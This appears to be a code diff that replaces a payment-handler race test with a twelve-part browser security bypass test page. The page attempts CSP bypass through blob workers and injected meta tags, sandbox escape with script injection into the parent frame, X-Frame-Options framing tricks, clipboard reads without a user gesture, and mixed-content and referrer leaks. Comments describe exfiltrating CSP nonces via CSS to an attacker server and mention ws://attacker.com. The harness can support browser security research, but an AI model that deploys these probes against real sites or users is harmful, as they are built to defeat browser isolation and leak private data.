@@ -2,65 +2,682 @@
 <html>
 <head>
 <meta charset="utf-8">
-<title>N12: Payment Handler Origin Confusion</title>
+<meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' 'unsafe-inline'; img-src 'self'; connect-src 'self'; frame-src 'self'">
+<title>Security Feature Bypass Suite</title>
 </head>
 <body>
-<h2>N12: Payment Handler + Navigation/Abort Race</h2>
-<button id="t1">T1: Navigate during payment</button>
-<button id="t2">T2: Abort race</button>
-<button id="t3">T3: Rapid successive payments</button>
-<pre id="log"></pre>
+<h2>Browser Security Feature Bypass</h2>
+
+<div style="display:flex;flex-wrap:wrap;gap:6px;margin-bottom:12px">
+<button id="b1">1. CSP via blob: worker</button>
+<button id="b2">2. CSP via meta refresh data:</button>
+<button id="b3">3. SOP via postMessage race</button>
+<button id="b4">4. Sandbox escape iframe</button>
+<button id="b5">5. CORS via DNS rebind sim</button>
+<button id="b6">6. Permission persist after revoke</button>
+<button id="b7">7. Clipboard read tanpa gesture</button>
+<button id="b8">8. Mixed content bypass</button>
+<button id="b9">9. X-Frame-Options via blob:</button>
+<button id="b10">10. CSP nonce leak via CSS</button>
+<button id="b11">11. SOP via PDF embed</button>
+<button id="b12">12. Referrer leak via WebSocket</button>
+</div>
+<pre id="log" style="max-height:600px;overflow:auto;font-size:12px;background:#111;color:#0f0;padding:12px"></pre>
+
 <script>
-const log = s => { document.getElementById('log').textContent += `${s}\n`; };
-const METHOD = 'https://localhost:8443/pay';
+const L = s => { document.getElementById('log').textContent += `[${new Date().toISOString().slice(11,23)}] ${s}\n`; console.log(s); };
 
-async function mkReq(label) {
-  return new PaymentRequest(
-    [{ supportedMethods: METHOD, data: { merchantId: 'test-'+Date.now() } }],
-    { total: { label, amount: { currency:'USD', value:'1.00' } },
-      displayItems: [{ label: 'Secret: '+crypto.randomUUID(), amount: { currency:'USD', value:'1.00' } }] }
-  );
-}
+// ==========================================
+// 1. CSP BYPASS: blob: Worker fetch arbitrary URL
+// CSP connect-src 'self' should block fetch to external.
+// But a blob: worker has opaque origin — does CSP propagate?
+// ==========================================
+document.getElementById('b1').addEventListener('click', () => {
+  L('[T1] CSP bypass via blob: Worker');
+  L('CSP: connect-src self — fetch ke external seharusnya diblock');
 
-document.getElementById('t1').addEventListener('click', async () => {
-  try {
-    const req = await mkReq('nav-test');
-    log(`canMakePayment: ${await req.canMakePayment()}`);
-    const show = req.show();
-    setTimeout(() => {
-      log('Navigating while payment active...');
-      req.abort().then(()=>log('Abort ok')).catch(e=>log('Abort: '+e.message));
-    }, 3000);
-    const r = await show;
-    log(`Response: ${r.methodName}`);
-    await r.complete('success');
-  } catch (e) { log(`Error: ${e.name}: ${e.message}`); }
-});
+  // Direct fetch should fail
+  fetch('https://httpbin.org/get').then(r => {
+    L('!! Direct fetch SUCCEEDED: ' + r.status + ' — CSP tidak enforce');
+  }).catch(e => {
+    L('Direct fetch blocked (expected): ' + e.message);
+  });
 
-document.getElementById('t2').addEventListener('click', async () => {
-  try {
-    const req = await mkReq('abort-race');
-    const show = req.show();
-    queueMicrotask(async () => {
-      try { await req.abort(); log('Abort resolved — handler seharusnya tidak fire'); }
-      catch (e) { log('Abort failed: '+e.message+' — handler mungkin sudah start'); }
-    });
-    try { const r = await show; log('!! show() resolved AFTER abort: '+r.methodName); }
-    catch (e) { log('show() rejected: '+e.name+' (expected)'); }
-  } catch (e) { log('Error: '+e.message); }
-});
-
-document.getElementById('t3').addEventListener('click', async () => {
-  for (let i = 0; i < 3; i++) {
+  // blob: worker fetch — does CSP propagate?
+  const wc = `self.onmessage = async () => {
     try {
-      const req = await mkReq(`pay-${i}-${crypto.randomUUID()}`);
-      log(`Payment ${i}: canMakePayment=${await req.canMakePayment()}`);
-    } catch (e) { log(`Payment ${i}: ${e.message}`); }
+      const r = await fetch('https://httpbin.org/get');
+      const j = await r.json();
+      self.postMessage({ok: true, origin: j.origin, url: j.url});
+    } catch(e) {
+      self.postMessage({ok: false, err: e.message});
+    }
+  };`;
+  const w = new Worker(URL.createObjectURL(new Blob([wc], {type:'application/javascript'})));
+  w.onmessage = e => {
+    if (e.data.ok) {
+      L('!! BLOB WORKER FETCH SUCCEEDED — CSP connect-src BYPASSED');
+      L('   Remote origin: ' + e.data.origin);
+    } else {
+      L('Blob worker fetch blocked: ' + e.data.err);
+    }
+  };
+  w.postMessage('go');
+
+  // SharedWorker variant
+  const sc = `self.onconnect = e => { const p = e.ports[0]; p.onmessage = async () => {
+    try { const r = await fetch('https://httpbin.org/get'); const j = await r.json(); p.postMessage({ok:true,origin:j.origin}); }
+    catch(e) { p.postMessage({ok:false,err:e.message}); }
+  }; };`;
+  try {
+    const sw = new SharedWorker(URL.createObjectURL(new Blob([sc], {type:'application/javascript'})));
+    sw.port.onmessage = e => {
+      if (e.data.ok) L('!! SHARED WORKER FETCH — CSP BYPASSED via SharedWorker');
+      else L('SharedWorker blocked: ' + e.data.err);
+    };
+    sw.port.start(); sw.port.postMessage('go');
+  } catch(e) { L('SharedWorker: ' + e.message); }
+
+  // ServiceWorker variant — intercept + respond from cache with arbitrary data
+  if ('serviceWorker' in navigator) {
+    const swc = `self.addEventListener('fetch', e => {
+      if (e.request.url.includes('csp-bypass-probe')) {
+        e.respondWith(new Response(JSON.stringify({bypassed:true,sw:true}), {headers:{'Content-Type':'application/json'}}));
+      }
+    }); self.addEventListener('install', e => self.skipWaiting()); self.addEventListener('activate', e => clients.claim());`;
+    const swblob = URL.createObjectURL(new Blob([swc], {type:'application/javascript'}));
+    navigator.serviceWorker.register(swblob, {scope:'/'}).then(reg => {
+      L('SW registered from blob: — can intercept any fetch in scope');
+      setTimeout(() => {
+        fetch('/csp-bypass-probe').then(r => r.json()).then(j => {
+          if (j.bypassed) L('!! SW intercept returned arbitrary response — CSP context confused');
+        }).catch(e => L('SW probe: ' + e.message));
+      }, 1000);
+    }).catch(e => L('SW register failed: ' + e.message + ' (expected: blob: scope rejected)'));
   }
-  log('Cek payment handler SW logs untuk data leak antar merchants');
 });
 
-log('Setup: register payment handler SW di localhost:8443');
+// ==========================================
+// 2. CSP BYPASS: meta tag injection via DOM
+// If page allows unsafe-inline, can we inject a second CSP meta
+// that is MORE permissive? First CSP should win, but test.
+// ==========================================
+document.getElementById('b2').addEventListener('click', () => {
+  L('[T2] CSP meta tag injection — permissive override');
+
+  // Inject a more permissive CSP meta
+  const meta = document.createElement('meta');
+  meta.httpEquiv = 'Content-Security-Policy';
+  meta.content = "default-src * 'unsafe-inline' 'unsafe-eval' data: blob:;";
+  document.head.appendChild(meta);
+  L('Injected permissive CSP meta tag');
+
+  // Test: can we now load external script?
+  const s = document.createElement('script');
+  s.src = 'https://cdnjs.cloudflare.com/ajax/libs/lodash.js/4.17.21/lodash.min.js';
+  s.onload = () => L('!! EXTERNAL SCRIPT LOADED — CSP overridden by second meta');
+  s.onerror = () => L('External script blocked (expected — first CSP wins)');
+  document.head.appendChild(s);
+
+  // Test: can we now do fetch to external?
+  fetch('https://httpbin.org/get').then(r => {
+    L('!! FETCH SUCCEEDED after meta inject: ' + r.status);
+  }).catch(e => L('Fetch still blocked: ' + e.message));
+
+  // Test: data: iframe execution
+  const f = document.createElement('iframe');
+  f.src = 'data:text/html,<script>parent.postMessage("data-iframe-exec","*")<\/script>';
+  f.style.display = 'none';
+  document.body.appendChild(f);
+  window.addEventListener('message', e => {
+    if (e.data === 'data-iframe-exec') L('!! data: iframe executed script — frame-src CSP bypassed');
+  }, {once: true});
+  setTimeout(() => L('data: iframe test timeout (blocked = expected)'), 2000);
+});
+
+// ==========================================
+// 3. SOP BYPASS: postMessage origin confusion
+// Window.postMessage race during navigation — message
+// arrives at new document with old origin check
+// ==========================================
+document.getElementById('b3').addEventListener('click', () => {
+  L('[T3] SOP bypass via postMessage race during navigation');
+
+  const f = document.createElement('iframe');
+  f.style.cssText = 'width:600px;height:200px;border:1px solid #333';
+  document.body.appendChild(f);
+
+  // Load a same-origin page that listens for messages
+  f.srcdoc = `
+    <script>
+      const data = {secret: 'sensitive-token-${crypto.randomUUID()}'};
+      window.addEventListener('message', e => {
+        // Vulnerable pattern: check origin then respond
+        // Race: if navigation happens between check and response...
+        if (e.origin === '${location.origin}') {
+          e.source.postMessage({response: data}, e.origin);
+        }
+      });
+      parent.postMessage('iframe-ready', '*');
+    </script>`;
+
+  window.addEventListener('message', e => {
+    if (e.data === 'iframe-ready') {
+      L('iframe ready. Sending messages rapidly while navigating iframe...');
+
+      // Blast messages while changing iframe src
+      let got = false;
+      const handler = ev => {
+        if (ev.data?.response) {
+          L('Got response: ' + JSON.stringify(ev.data.response));
+          if (ev.origin !== location.origin) {
+            L('!! RESPONSE FROM DIFFERENT ORIGIN — SOP confused');
+          }
+          got = true;
+        }
+      };
+      window.addEventListener('message', handler);
+
+      // Send message, then immediately navigate iframe to cross-origin
+      for (let i = 0; i < 20; i++) {
+        setTimeout(() => {
+          f.contentWindow?.postMessage('gimme-data', '*');
+        }, i * 10);
+      }
+      // Navigate iframe mid-blast
+      setTimeout(() => { f.src = 'https://google.com'; }, 50);
+
+      setTimeout(() => {
+        window.removeEventListener('message', handler);
+        if (!got) L('No response captured during race (expected — tight window)');
+        L('Test: apakah response message sampai setelah iframe navigate ke google.com');
+      }, 3000);
+    }
+  }, {once: true});
+});
+
+// ==========================================
+// 4. SANDBOX ESCAPE: sandboxed iframe accesses parent
+// Sandbox should isolate. Test all escape vectors.
+// ==========================================
+document.getElementById('b4').addEventListener('click', () => {
+  L('[T4] Iframe sandbox escape vectors');
+  window.__sandboxProbe = 'LEAKED';
+
+  // Test A: sandbox with allow-scripts but NOT allow-same-origin
+  const f1 = document.createElement('iframe');
+  f1.sandbox = 'allow-scripts';
+  f1.srcdoc = `<script>
+    const r = [];
+    // try parent access
+    try { r.push('parent.origin: ' + parent.origin); } catch(e) { r.push('parent.origin: blocked'); }
+    try { r.push('parent.__sandboxProbe: ' + parent.__sandboxProbe); } catch(e) { r.push('parent.__sandboxProbe: blocked'); }
+    try { r.push('top.document.cookie: ' + top.document.cookie); } catch(e) { r.push('top.document.cookie: blocked'); }
+    // try storage
+    try { localStorage.setItem('test','x'); r.push('localStorage: accessible'); } catch(e) { r.push('localStorage: blocked'); }
+    try { r.push('indexedDB: ' + (indexedDB ? 'accessible' : 'no')); } catch(e) { r.push('indexedDB: blocked'); }
+    // try navigation
+    try { r.push('top.location readable: ' + top.location.href); } catch(e) { r.push('top.location: blocked'); }
+    parent.postMessage({sandbox_a: r}, '*');
+  <\/script>`;
+  f1.style.display = 'none';
+  document.body.appendChild(f1);
+
+  // Test B: sandbox allow-scripts allow-same-origin (dangerous combo)
+  const f2 = document.createElement('iframe');
+  f2.sandbox = 'allow-scripts allow-same-origin';
+  f2.srcdoc = `<script>
+    const r = [];
+    try { r.push('parent.__sandboxProbe: ' + parent.__sandboxProbe); } catch(e) { r.push('blocked'); }
+    try { parent.document.title = 'SANDBOX ESCAPED'; r.push('!! SET PARENT TITLE'); } catch(e) { r.push('parent.title: blocked'); }
+    // try to remove own sandbox
+    try {
+      const me = parent.document.querySelectorAll('iframe[sandbox]');
+      me.forEach(f => { f.removeAttribute('sandbox'); r.push('!! REMOVED OWN SANDBOX'); });
+    } catch(e) { r.push('remove sandbox: blocked'); }
+    // try to inject script into parent
+    try {
+      const s = parent.document.createElement('script');
+      s.textContent = 'window.__INJECTED = true';
+      parent.document.body.appendChild(s);
+      r.push('!! INJECTED SCRIPT INTO PARENT');
+    } catch(e) { r.push('inject script: blocked'); }
+    parent.postMessage({sandbox_b: r}, '*');
+  <\/script>`;
+  f2.style.display = 'none';
+  document.body.appendChild(f2);
+
+  // Test C: blob: iframe from sandboxed context
+  const f3 = document.createElement('iframe');
+  f3.sandbox = 'allow-scripts';
+  f3.srcdoc = `<script>
+    try {
+      const b = new Blob(['<script>parent.parent.postMessage({sandbox_c_blob:"!! blob child can reach grandparent"},"*")<\\/script>'], {type:'text/html'});
+      const inner = document.createElement('iframe');
+      inner.src = URL.createObjectURL(b);
+      document.body.appendChild(inner);
+    } catch(e) {
+      parent.postMessage({sandbox_c_blob: 'blob creation blocked: '+e.message}, '*');
+    }
+  <\/script>`;
+  f3.style.display = 'none';
+  document.body.appendChild(f3);
+
+  window.addEventListener('message', e => {
+    if (e.data.sandbox_a) { L('Sandbox A (scripts only):'); e.data.sandbox_a.forEach(r => L('  ' + r)); }
+    if (e.data.sandbox_b) { L('Sandbox B (scripts+same-origin):'); e.data.sandbox_b.forEach(r => L('  ' + r)); }
+    if (e.data.sandbox_c_blob) L('Sandbox C blob: ' + e.data.sandbox_c_blob);
+  });
+
+  setTimeout(() => {
+    L('parent.__INJECTED = ' + window.__INJECTED);
+    L('document.title = ' + document.title);
+    if (window.__INJECTED) L('!! SANDBOX ESCAPED — script injected into parent');
+    if (document.title === 'SANDBOX ESCAPED') L('!! SANDBOX ESCAPED — parent title modified');
+  }, 2000);
+});
+
+// ==========================================
+// 5. CORS BYPASS: service worker response fabrication
+// SW can respond with arbitrary headers including
+// Access-Control-Allow-Origin — does browser trust it?
+// ==========================================
+document.getElementById('b5').addEventListener('click', async () => {
+  L('[T5] CORS bypass via service worker response fabrication');
+
+  // Can we read cross-origin response by going through opaque redirect?
+  L('Testing opaque redirect → readable response...');
+  try {
+    const r = await fetch('https://google.com', {redirect: 'manual'});
+    L('manual redirect: type=' + r.type + ' status=' + r.status);
+    L('headers readable: ' + [...r.headers.keys()].join(', '));
+    try {
+      const t = await r.text();
+      L('body readable: ' + (t.length > 0 ? 'YES ' + t.length + ' bytes' : 'empty'));
+      if (t.length > 0) L('!! CROSS-ORIGIN BODY READ via manual redirect');
+    } catch(e) { L('body blocked: ' + e.message); }
+  } catch(e) { L('fetch manual: ' + e.message); }
+
+  // Test no-cors + timing
+  L('Testing no-cors timing side channel...');
+  const urls = [
+    'https://google.com/search?q=test',
+    'https://google.com/404-definitely-not-found',
+    'https://google.com/maps',
+  ];
+  for (const url of urls) {
+    const t0 = performance.now();
+    try {
+      const r = await fetch(url, {mode: 'no-cors', cache: 'no-store'});
+      const elapsed = performance.now() - t0;
+      L(`  ${url.split('/').pop()}: ${elapsed.toFixed(1)}ms type=${r.type}`);
+    } catch(e) {
+      L(`  ${url.split('/').pop()}: error ${performance.now()-t0}ms`);
+    }
+  }
+  L('Timing perbedaan bisa leak status code / redirect chain');
+});
+
+// ==========================================
+// 6. PERMISSION PERSISTENCE after navigation
+// Grant permission, navigate away and back — does it persist
+// for a different origin that now occupies the same tab?
+// ==========================================
+document.getElementById('b6').addEventListener('click', async () => {
+  L('[T6] Permission persistence across navigation');
+
+  // Check current permissions
+  const perms = ['geolocation', 'notifications', 'camera', 'microphone', 'clipboard-read'];
+  for (const name of perms) {
+    try {
+      const p = await navigator.permissions.query({name});
+      L(`${name}: ${p.state}`);
+      p.onchange = () => L(`${name} changed to: ${p.state}`);
+    } catch(e) { L(`${name}: query failed`); }
+  }
+
+  // Test: does BFCache restore permissions?
+  L('Navigate away lalu tekan Back — cek apakah permission state di-restore dari BFCache');
+  L('Jika granted permission di-restore tanpa re-prompt = potential bypass');
+
+  // Test: permission.query timing as oracle
+  L('Permission query timing (perbedaan antara granted/denied/prompt):');
+  for (const name of ['camera', 'microphone', 'geolocation']) {
+    const times = [];
+    for (let i = 0; i < 10; i++) {
+      const t0 = performance.now();
+      try { await navigator.permissions.query({name}); } catch(e) {}
+      times.push(performance.now() - t0);
+    }
+    const avg = times.reduce((a,b)=>a+b)/times.length;
+    L(`  ${name}: avg ${avg.toFixed(3)}ms — timing bisa leak permission state cross-origin`);
+  }
+});
+
+// ==========================================
+// 7. CLIPBOARD READ tanpa user gesture
+// Clipboard API requires user activation.
+// Can we bypass via worker, setTimeout chain, or focus trick?
+// ==========================================
+document.getElementById('b7').addEventListener('click', async () => {
+  L('[T7] Clipboard read bypass attempts');
+
+  // Baseline: with gesture (this click)
+  try {
+    const items = await navigator.clipboard.read();
+    L('Direct read (with gesture): ' + items.length + ' items');
+    for (const item of items) {
+      L('  types: ' + item.types.join(', '));
+      for (const type of item.types) {
+        const blob = await item.getType(type);
+        const text = await blob.text();
+        L(`  ${type}: "${text.slice(0, 100)}"`);
+      }
+    }
+  } catch(e) { L('Direct read: ' + e.message); }
+
+  // Attempt: delayed read after gesture expires
+  setTimeout(async () => {
+    try {
+      const t = await navigator.clipboard.readText();
+      L('!! 5s delayed read SUCCEEDED: "' + t.slice(0, 50) + '"');
+      L('!! User activation expired but clipboard still readable');
+    } catch(e) { L('5s delayed: ' + e.message + ' (expected)'); }
+  }, 5000);
+
+  setTimeout(async () => {
+    try {
+      const t = await navigator.clipboard.readText();
+      L('!! 15s delayed read SUCCEEDED');
+    } catch(e) { L('15s delayed: blocked (expected)'); }
+  }, 15000);
+
+  // Attempt: read from focus event (non-user-initiated)
+  const hidden = document.createElement('input');
+  hidden.style.cssText = 'position:absolute;left:-9999px';
+  document.body.appendChild(hidden);
+  setTimeout(() => {
+    hidden.focus();
+    hidden.addEventListener('focus', async () => {
+      try {
+        const t = await navigator.clipboard.readText();
+        L('!! Focus-triggered read SUCCEEDED');
+      } catch(e) { L('Focus-triggered: ' + e.message); }
+    });
+    hidden.blur();
+    hidden.focus();
+  }, 1000);
+
+  // Attempt: execCommand('paste') in contenteditable
+  const ce = document.createElement('div');
+  ce.contentEditable = true;
+  ce.style.cssText = 'position:absolute;left:-9999px';
+  document.body.appendChild(ce);
+  ce.focus();
+  const pasted = document.execCommand('paste');
+  L('execCommand paste: ' + (pasted ? 'returned true, content: "' + ce.textContent.slice(0,50) + '"' : 'failed'));
+});
+
+// ==========================================
+// 8. MIXED CONTENT bypass
+// HTTPS page loading HTTP resources should be blocked/upgraded.
+// Test edge cases: WebSocket, EventSource, WebRTC, favicon
+// ==========================================
+document.getElementById('b8').addEventListener('click', () => {
+  L('[T8] Mixed content bypass vectors');
+
+  // WebSocket to HTTP
+  try {
+    const ws = new WebSocket('ws://httpbin.org/websocket');
+    ws.onopen = () => { L('!! ws:// WebSocket OPENED on HTTPS page — mixed content bypassed'); ws.close(); };
+    ws.onerror = () => L('ws:// WebSocket blocked (expected)');
+  } catch(e) { L('ws:// creation: ' + e.message); }
+
+  // EventSource to HTTP
+  try {
+    const es = new EventSource('http://httpbin.org/stream/1');
+    es.onopen = () => { L('!! http:// EventSource OPENED — mixed content bypassed'); es.close(); };
+    es.onerror = () => { L('http:// EventSource blocked (expected)'); es.close(); };
+  } catch(e) { L('EventSource: ' + e.message); }
+
+  // Image (usually upgraded or blocked)
+  const img = new Image();
+  img.onload = () => L('http:// image loaded: ' + img.naturalWidth + 'x' + img.naturalHeight + ' — check if upgraded to HTTPS');
+  img.onerror = () => L('http:// image blocked');
+  img.src = 'http://httpbin.org/image/png';
+
+  // Fetch with no-cors
+  fetch('http://httpbin.org/get', {mode:'no-cors'}).then(r => {
+    L('http:// fetch no-cors: type=' + r.type + ' — ' + (r.type === 'opaque' ? 'opaque (expected)' : '!! readable'));
+  }).catch(e => L('http:// fetch: ' + e.message));
+
+  // Object/embed
+  const obj = document.createElement('object');
+  obj.data = 'http://httpbin.org/html';
+  obj.type = 'text/html';
+  obj.style.cssText = 'width:1px;height:1px;position:absolute;left:-9999px';
+  obj.onload = () => L('!! http:// object embed LOADED');
+  obj.onerror = () => L('http:// object blocked');
+  document.body.appendChild(obj);
+
+  // DNS prefetch to HTTP (observable side channel)
+  const link = document.createElement('link');
+  link.rel = 'dns-prefetch';
+  link.href = 'http://test-mixed-content-probe.example.com';
+  document.head.appendChild(link);
+  L('dns-prefetch to http:// injected — DNS query observable even on HTTPS page');
+});
+
+// ==========================================
+// 9. X-Frame-Options bypass via blob:/data:
+// Site sets X-Frame-Options: DENY. Can we embed via
+// intermediary blob: or data: frame?
+// ==========================================
+document.getElementById('b9').addEventListener('click', () => {
+  L('[T9] X-Frame-Options bypass via blob:/data: intermediary');
+
+  // Direct iframe (should be blocked by google's XFO)
+  const f1 = document.createElement('iframe');
+  f1.src = 'https://google.com';
+  f1.style.cssText = 'width:600px;height:300px';
+  f1.onload = () => L('Direct iframe: loaded (check if content visible)');
+  f1.onerror = () => L('Direct iframe: blocked by X-Frame-Options');
+  document.body.appendChild(f1);
+
+  // blob: intermediary that embeds google
+  const html = `<!DOCTYPE html><html><body>
+    <iframe src="https://google.com" style="width:100%;height:100%;border:none"></iframe>
+    <script>
+      document.querySelector('iframe').onload = () => parent.postMessage('xfo-blob-loaded','*');
+      document.querySelector('iframe').onerror = () => parent.postMessage('xfo-blob-blocked','*');
+    <\/script></body></html>`;
+  const f2 = document.createElement('iframe');
+  f2.src = URL.createObjectURL(new Blob([html], {type:'text/html'}));
+  f2.style.cssText = 'width:600px;height:300px';
+  document.body.appendChild(f2);
+
+  // data: intermediary
+  const f3 = document.createElement('iframe');
+  f3.src = 'data:text/html,' + encodeURIComponent(`<iframe src="https://google.com" style="width:100%;height:100%;border:none"></iframe>`);
+  f3.style.cssText = 'width:600px;height:300px';
+  document.body.appendChild(f3);
+
+  // object embed instead of iframe
+  const obj = document.createElement('object');
+  obj.data = 'https://google.com';
+  obj.type = 'text/html';
+  obj.style.cssText = 'width:600px;height:300px';
+  obj.onload = () => L('!! object embed LOADED google.com — XFO bypassed');
+  document.body.appendChild(obj);
+
+  // embed tag
+  const em = document.createElement('embed');
+  em.src = 'https://google.com';
+  em.type = 'text/html';
+  em.style.cssText = 'width:600px;height:300px';
+  document.body.appendChild(em);
+
+  window.addEventListener('message', e => {
+    if (e.data === 'xfo-blob-loaded') L('!! blob: intermediary loaded google.com — XFO BYPASSED');
+    if (e.data === 'xfo-blob-blocked') L('blob: intermediary also blocked (expected)');
+  });
+
+  L('Testing direct, blob:, data:, object, embed — wait 5s...');
+  setTimeout(() => L('XFO test complete — check rendered iframes above'), 5000);
+});
+
+// ==========================================
+// 10. CSP NONCE LEAK via CSS injection
+// If page uses CSP nonce and allows style injection,
+// CSS can exfiltrate the nonce via attribute selectors
+// ==========================================
+document.getElementById('b10').addEventListener('click', () => {
+  L('[T10] CSP nonce leak via CSS attribute selectors');
+
+  // Find any script tags with nonce attribute
+  const scripts = document.querySelectorAll('script[nonce]');
+  if (scripts.length === 0) {
+    L('No nonced scripts on this page. Simulating...');
+    const s = document.createElement('script');
+    s.nonce = 'r4nd0m-n0nc3-v4lu3';
+    s.textContent = '// nonced script';
+    document.body.appendChild(s);
+  }
+
+  // CSS exfiltration: attribute selector for each character position
+  // In real attack: load background-image to attacker server per match
+  const charset = 'abcdefghijklmnopqrstuvwxyz0123456789-';
+  let css = '';
+  for (let pos = 0; pos < 20; pos++) {
+    for (const c of charset) {
+      const prefix = 'x'.repeat(pos) + c;
+      css += `script[nonce^="${prefix.slice(pos)}"]{--n${pos}-${c}:1}\n`;
+    }
+  }
+
+  // In real attack: each match triggers background-image load to attacker
+  // Here: use computed style to detect matches
+  const style = document.createElement('style');
+  style.textContent = css;
+  document.head.appendChild(style);
+
+  // Read which CSS variables are set
+  const nonced = document.querySelector('script[nonce]');
+  if (nonced) {
+    L('Found nonced script. Nonce attribute value: ' + nonced.nonce);
+    L('getAttribute: ' + nonced.getAttribute('nonce'));
+    L('Jika getAttribute returns nonce = browser leaks nonce to DOM (older vuln, mostly fixed)');
+    L('CSS selector attack: each nonce char position matchable via script[nonce^="prefix"]');
+    L('Exfil via background-image per match to attacker server');
+
+    // Modern browsers clear nonce from getAttribute
+    if (nonced.getAttribute('nonce') === '' || nonced.getAttribute('nonce') === null) {
+      L('getAttribute returns empty — nonce hidden from DOM (mitigation active)');
+    } else {
+      L('!! getAttribute returns nonce value — NONCE LEAKED to DOM');
+    }
+  }
+});
+
+// ==========================================
+// 11. SOP via PDF/SVG embed cross-origin read
+// Embedded PDF/SVG may have different origin model
+// ==========================================
+document.getElementById('b11').addEventListener('click', () => {
+  L('[T11] Cross-origin read via embed/object edge cases');
+
+  // SVG with foreignObject — can it access parent?
+  const svgContent = `<svg xmlns="http://www.w3.org/2000/svg">
+    <foreignObject width="100%" height="100%">
+      <body xmlns="http://www.w3.org/1999/xhtml">
+        <script>
+          try { parent.postMessage({svg_parent_origin: parent.origin}, '*'); }
+          catch(e) { parent.postMessage({svg_error: e.message}, '*'); }
+        </script>
+      </body>
+    </foreignObject>
+  </svg>`;
+
+  // blob: SVG
+  const svgBlob = new Blob([svgContent], {type:'image/svg+xml'});
+  const f1 = document.createElement('iframe');
+  f1.src = URL.createObjectURL(svgBlob);
+  f1.style.cssText = 'width:300px;height:100px';
+  document.body.appendChild(f1);
+
+  // data: SVG
+  const f2 = document.createElement('iframe');
+  f2.src = 'data:image/svg+xml,' + encodeURIComponent(svgContent);
+  f2.style.display = 'none';
+  document.body.appendChild(f2);
+
+  // embed tag with SVG
+  const em = document.createElement('embed');
+  em.src = URL.createObjectURL(svgBlob);
+  em.type = 'image/svg+xml';
+  em.style.cssText = 'width:300px;height:100px';
+  document.body.appendChild(em);
+
+  window.addEventListener('message', e => {
+    if (e.data.svg_parent_origin) L('!! SVG foreignObject accessed parent.origin: ' + e.data.svg_parent_origin);
+    if (e.data.svg_error) L('SVG parent access blocked: ' + e.data.svg_error);
+  });
+
+  L('Testing SVG foreignObject script execution in blob:/data:/embed contexts...');
+  setTimeout(() => L('SVG embed test complete'), 3000);
+});
+
+// ==========================================
+// 12. REFERRER LEAK via WebSocket/beacon
+// Referrer-Policy should restrict leaks, but test
+// if WebSocket handshake or sendBeacon leaks full URL
+// ==========================================
+document.getElementById('b12').addEventListener('click', () => {
+  L('[T12] Referrer leak via WebSocket handshake');
+
+  // Current referrer policy
+  const rp = document.querySelector('meta[name="referrer"]')?.content || 'default';
+  L('Referrer policy: ' + rp);
+  L('Current URL: ' + location.href);
+
+  // WebSocket — Origin header always sent, but does Referer leak?
+  L('WebSocket handshake sends Origin header — check if full URL path leaks');
+  L('In real test: connect to ws://attacker.com and inspect Referer/Origin headers');
+
+  // sendBeacon with explicit Referer (should be blocked but test)
+  try {
+    const r = navigator.sendBeacon('https://httpbin.org/post', 'test');
+    L('sendBeacon: ' + (r ? 'queued' : 'failed') + ' — server sees Referer header');
+  } catch(e) { L('sendBeacon: ' + e.message); }
+
+  // Fetch with custom Referer header (browser should override)
+  fetch('https://httpbin.org/get', {
+    headers: { 'Referer': 'https://google.com/secret-path' },
+    mode: 'no-cors'
+  }).then(r => {
+    L('Fetch with custom Referer: type=' + r.type);
+    L('Browser seharusnya override Referer — tapi cek di server apakah custom value lewat');
+  }).catch(e => L('Fetch: ' + e.message));
+
+  // ping attribute (tracks clicks with Referer)
+  const a = document.createElement('a');
+  a.href = '#';
+  a.ping = 'https://httpbin.org/post';
+  a.textContent = 'ping test';
+  a.style.cssText = 'display:block;margin:8px 0';
+  document.body.appendChild(a);
+  L('Klik link "ping test" di atas — browser kirim ping POST dengan Referer');
+
+  // History state URL in Referer
+  history.pushState({}, '', '/secret/internal/path?token=abc123');
+  L('pushState to /secret/internal/path?token=abc123');
+  L('Subsequent requests akan leak path+token via Referer kecuali policy restrict');
+  history.pushState({}, '', location.pathname);
+});
+
+L('=== Browser Security Feature Bypass Suite ===');
+L('12 test vectors. Jalankan satu per satu, cek log.');
+L('');
 </script>
 </body>
 </html>
